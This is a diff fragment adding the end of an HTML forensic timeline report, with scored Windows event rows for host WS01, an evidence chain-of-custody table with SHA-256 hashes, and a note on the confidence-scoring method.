+          <td class="mono">powershell.exe -ExecutionPolicy Bypass -File &#34;C:\Program Files\CorpIT\inventory.ps1&#34;</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 02:16:57.315</td>
+          <td>WS01</td>
+          <td class="mono">System 7036<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">[7036] Service state change. param1: Background Intelligent Transfer Service; param2: running</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 02:17:11.631</td>
+          <td>WS01</td>
+          <td class="mono">Security 4672<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">[4672] Special privileges assigned to new logon. SubjectUserName: SYSTEM; PrivilegeList: SeAssignPrimaryTokenPrivilege SeTcbPrivilege</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h2>Chain of custody</h2>
+  <div class="scroll">
+    <table>
+      <thead><tr><th>Evidence file</th><th class="num">Bytes</th><th class="num">Parsed</th><th class="num">Rejected</th><th>SHA-256 before</th><th>SHA-256 after</th><th>Status</th></tr></thead>
+      <tbody>
+        <tr><td class="mono">data\S0\plaso.jsonl</td><td class="num">124239</td><td class="num">91</td>
+          <td class="num">0</td><td class="mono">d11bac8209df54dd67fd10044fc537e18f3a4afaf9f91aba8fe303b80fa26601</td><td class="mono">d11bac8209df54dd67fd10044fc537e18f3a4afaf9f91aba8fe303b80fa26601</td>
+          <td class="status-ok">VERIFIED</td></tr>
+        <tr><td class="mono">data\S0\hayabusa.jsonl</td><td class="num">35589</td><td class="num">67</td>
+          <td class="num">0</td><td class="mono">90357c4e7868a6c2ddf4fba2976314e58afb7a879041715625a2ccc6ff3f963c</td><td class="mono">90357c4e7868a6c2ddf4fba2976314e58afb7a879041715625a2ccc6ff3f963c</td>
+          <td class="status-ok">VERIFIED</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h2>Method</h2>
+  <div class="legend">
+    <code>C_event = R &times; K &times; T</code>.
+    R is source reliability: DC EVTX 0.95, endpoint EVTX 0.85, USN 0.75, $FN 0.70, $SI 0.55.
+    K is clock confidence, <code>1 / (1 + 0.25 &middot; |offset h|)</code>, applied after an Event 4616 jump of at least 60 s.
+    T is timestamp trust: 0.3 when $SI predates $FN or the USN create record, 0.2 if it is also whole-second, 0.8 for a whole-second $SI alone.<br>
+    <code>C_claim = 1 &minus; &prod;(1 &minus; C_event)</code>, a noisy-OR over independent, de-duplicated evidence.
+    <span class="missed">MISSED</span> marks a true phase with no surviving evidence. A dashed outline marks a claim that is not in the ground truth.
+  </div>
+</main>
+<script>
+  (function () {
+    var box = document.getElementById("onlyMapped"), table = document.getElementById("timeline");
+    box.addEventListener("change", function () { table.classList.toggle("only-mapped", box.checked); });
+  })();
+</script>
+</body>
+</html>
